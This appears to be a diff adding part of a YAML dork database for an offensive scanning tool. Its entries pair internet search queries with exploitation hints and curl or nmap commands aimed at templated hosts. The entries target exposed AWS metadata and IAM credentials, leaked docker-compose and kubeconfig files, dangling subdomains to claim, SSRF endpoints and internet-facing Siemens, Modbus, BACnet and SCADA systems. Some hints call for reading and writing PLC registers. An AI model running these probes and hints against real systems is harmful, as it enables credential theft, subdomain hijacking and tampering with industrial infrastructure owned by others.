+  - dork: '"ec2-" "amazonaws.com" http.html:"Index of /"'
+    severity: "High"
+    description: "AWS EC2 instance with open directory listing."
+    hint: "Enumerate files, check for credentials and key material."
+    tags: ["aws", "ec2", "cloud"]
+    action: "curl -sk http://169.254.169.254/latest/meta-data/ --max-time 2 || true"
+
+  - dork: 'http.html:"identityToken" http.html:"amazonaws.com"'
+    severity: "Critical"
+    description: "AWS EC2 metadata token or IAM role credentials exposed."
+    hint: "Extract IAM credentials and call AWS STS get-caller-identity."
+    tags: ["aws", "iam", "cloud", "credentials"]
+    action: "curl -skL {host} | grep -i 'identityToken\\|AccessKey' || true"
+
+  - dork: '"docker-compose.yml" http.title:"Index of /"'
+    severity: "High"
+    description: "docker-compose.yml exposed — may contain service credentials."
+    hint: "Download and parse for DB passwords, API keys, S3 buckets."
+    tags: ["docker", "config", "leak"]
+    action: "curl -skL {host}/docker-compose.yml | grep -E 'password|key|secret' || true"
+
+  - dork: '"Kubernetes" http.html:"kubeconfig"'
+    severity: "Critical"
+    description: "Kubeconfig file exposed via HTTP — full cluster access."
+    hint: "Download kubeconfig and test with kubectl."
+    tags: ["kubernetes", "k8s", "credentials"]
+    action: "curl -skL {host} | grep -i 'kubeconfig' || true"
+
+
+# ══════════════════════════════════════════════════════════════
+#  DOMAIN TAKEOVER
+# ══════════════════════════════════════════════════════════════
+domain_takeover:
+  - dork: 'http.html:"GitHub Pages site here"'
+    severity: "High"
+    description: "Potential GitHub Pages subdomain takeover."
+    hint: "Verify CNAME is dangling, claim by creating GH Pages repo."
+    tags: ["dns", "takeover", "github"]
+    action: "curl -skL {host} | grep -i 'github pages site here' || true"
+
+  - dork: 'http.html:"The specified bucket does not exist"'
+    severity: "High"
+    description: "AWS S3 bucket subdomain takeover candidate."
+    hint: "Register the missing S3 bucket to claim subdomain."
+    tags: ["aws", "s3", "takeover"]
+    action: "curl -skL https://{host} | grep -i 'bucket does not exist' || true"
+
+  - dork: 'http.html:"Fastly error: unknown domain"'
+    severity: "High"
+    description: "Fastly CDN dangling CNAME — subdomain takeover possible."
+    hint: "Claim hostname via Fastly by adding it to your service."
+    tags: ["fastly", "cdn", "takeover"]
+    action: "curl -skL {host} | grep -i 'fastly' || true"
+
+  - dork: 'http.html:"NoSuchBucket"'
+    severity: "High"
+    description: "AWS S3 NoSuchBucket response — classic takeover signal."
+    hint: "Create an S3 bucket matching the CNAME to claim the subdomain."
+    tags: ["aws", "s3", "takeover"]
+    action: "curl -skL {host} | grep -i 'NoSuchBucket' || true"
+
+  - dork: 'http.html:"Heroku | No such app"'
+    severity: "High"
+    description: "Heroku dangling CNAME — subdomain takeover candidate."
+    hint: "Register an app on Heroku with the target subdomain as custom domain."
+    tags: ["heroku", "paas", "takeover"]
+    action: "curl -skL {host} | grep -i 'heroku' || true"
+
+
+# ══════════════════════════════════════════════════════════════
+#  SSRF & REQUEST FORGERY VECTORS
+# ══════════════════════════════════════════════════════════════
+ssrf_vectors:
+  - dork: 'http.html:"internal" http.html:"169.254.169.254"'
+    severity: "Critical"
+    description: "SSRF response leaking AWS metadata endpoint."
+    hint: "Full IMDS access — extract IAM credentials."
+    tags: ["ssrf", "aws", "imds"]
+    action: "curl -skL {host} | grep '169.254.169.254' || true"
+
+  - dork: '"X-Forwarded-For" "127.0.0.1" http.status:200'
+    severity: "Medium"
+    description: "Server trusting X-Forwarded-For for IP whitelist bypass."
+    hint: "Add X-Forwarded-For: 127.0.0.1 to access internal routes."
+    tags: ["ssrf", "bypass", "xff"]
+    action: "curl -sk -H 'X-Forwarded-For: 127.0.0.1' {host}/admin | head || true"
+
+  - dork: 'http.html:"url=" http.html:"http://localhost"'
+    severity: "High"
+    description: "Potential SSRF via URL parameter with localhost reference."
+    hint: "Test the url= parameter with cloud metadata endpoints."
+    tags: ["ssrf", "localhost", "redirect"]
+    action: "curl -skL '{host}?url=http://169.254.169.254/latest/meta-data/' | head || true"
+
+
+# ══════════════════════════════════════════════════════════════
+#  NETWORK & ICS / SCADA
+# ══════════════════════════════════════════════════════════════
+ics_scada:
+  - dork: 'port:102 product:"Siemens"'
+    severity: "Critical"
+    description: "Siemens S7 PLC exposed — industrial control system."
+    hint: "Use snap7 library or plcscan to interact with PLC."
+    tags: ["ics", "scada", "plc", "siemens"]
+    action: "nmap -p102 --script s7-info {ip} 2>/dev/null | head || true"
+
+  - dork: 'port:502 product:"Modbus"'
+    severity: "Critical"
+    description: "Modbus industrial protocol exposed to internet."
+    hint: "Use modbuspal or pymodbus to read/write coils and registers."
+    tags: ["modbus", "ics", "scada"]
+    action: "nmap -p502 --script modbus-discover {ip} 2>/dev/null | head || true"
+
+  - dork: 'http.title:"SCADA" port:80'
+    severity: "Critical"
+    description: "SCADA web interface exposed publicly."
+    hint: "Test default credentials and unauthenticated control access."
+    tags: ["scada", "ics", "industrial"]
+    action: "curl -skL {host} | grep -i 'scada' || true"
+
+  - dork: 'product:"BACnet/IP"'
+    severity: "High"
+    description: "BACnet building automation device exposed."
+    hint: "Use BACnet discovery tools to read device properties."
+    tags: ["bacnet", "ics", "building"]
+    action: "nmap -p47808 --script bacnet-info {ip}/ud 2>/dev/null | head || true"
